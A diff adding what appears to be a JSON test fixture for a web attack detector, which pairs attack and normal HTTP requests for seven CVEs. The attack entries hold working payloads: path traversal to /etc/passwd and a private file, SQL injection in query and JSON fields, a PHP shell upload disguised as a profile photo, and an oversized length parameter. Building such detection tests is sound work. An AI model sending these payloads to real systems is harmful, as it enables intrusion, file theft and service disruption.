@@ -1,0 +1,147 @@
+[
+  {
+    "id": "CVE-2026-156255",
+    "cases": [
+      {
+        "attack": {
+          "method": "GET",
+          "url": "/cgi-bin/container.cgi?CMD=install&c_name=../../etc/passwd",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/cgi-bin/container.cgi?CMD=install&c_name=default",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-148703",
+    "cases": [
+      {
+        "attack": {
+          "method": "POST",
+          "url": "/importFiltersFilterAction.action",
+          "body": "{\"filterBodyPartSubConditions\":[{\"tableName\":\"v_devices\",\"columnName\":\"deviceName) OR 1=1 --\"}]}",
+          "headers": {
+            "Content-Type": "application/json"
+          }
+        },
+        "normal": {
+          "method": "POST",
+          "url": "/importFiltersFilterAction.action",
+          "body": "{\"filterBodyPartSubConditions\":[{\"tableName\":\"v_devices\",\"columnName\":\"deviceName\"}]}",
+          "headers": {
+            "Content-Type": "application/json"
+          }
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-155820",
+    "cases": [
+      {
+        "attack": {
+          "method": "POST",
+          "url": "/guru/profile/update",
+          "body": "--X\r\nContent-Disposition: form-data; name=\"photo\"; filename=\"shell.php\"\r\nContent-Type: application/x-php\r\n\r\n<?php echo 1; ?>\r\n--X--\r\n",
+          "headers": {
+            "Content-Type": "multipart/form-data; boundary=X"
+          }
+        },
+        "normal": {
+          "method": "POST",
+          "url": "/guru/profile/update",
+          "body": "--X\r\nContent-Disposition: form-data; name=\"photo\"; filename=\"avatar.jpg\"\r\nContent-Type: image/jpeg\r\n\r\n\u0000\u0001\u0002\r\n--X--\r\n",
+          "headers": {
+            "Content-Type": "multipart/form-data; boundary=X"
+          }
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-77209",
+    "cases": [
+      {
+        "attack": {
+          "method": "GET",
+          "url": "/flowable-rest/service/management/tables/ACT_RU_TASK/data?orderAscendingColumn=NAME%2C(SELECT%201)%20--&orderDescendingColumn=ID",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/flowable-rest/service/management/tables/ACT_RU_TASK/data?orderAscendingColumn=NAME&orderDescendingColumn=ID",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-157867",
+    "cases": [
+      {
+        "attack": {
+          "method": "GET",
+          "url": "/api/daq?sids=%7B%22length%22%3A1000000000%7D",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/api/daq?sids=%5B%22tag1%22%2C%22tag2%22%5D",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-157911",
+    "cases": [
+      {
+        "attack": {
+          "method": "GET",
+          "url": "/files/%2e%2e%2fprivate%2ffiles%2fsecret.pdf",
+          "body": null,
+          "headers": {}
+        },
+        "normal": {
+          "method": "GET",
+          "url": "/private/files/world/map.json",
+          "body": null,
+          "headers": {}
+        }
+      }
+    ]
+  },
+  {
+    "id": "CVE-2026-156585",
+    "cases": [
+      {
+        "attack": {
+          "method": "POST",
+          "url": "/cgi-bin/cstecgi.cgi",
+          "body": "getCrpcConfig",
+          "headers": {
+            "Content-Type": "application/json"
+          }
+        },
+        "normal": {
+          "method": "POST",
+          "url": "/cgi-bin/cstecgi.cgi",
+          "body": "getLogin",
+          "headers": {
+            "Content-Type": "application/json"
+          }
+        }
+      }
+    ]
+  }
+]
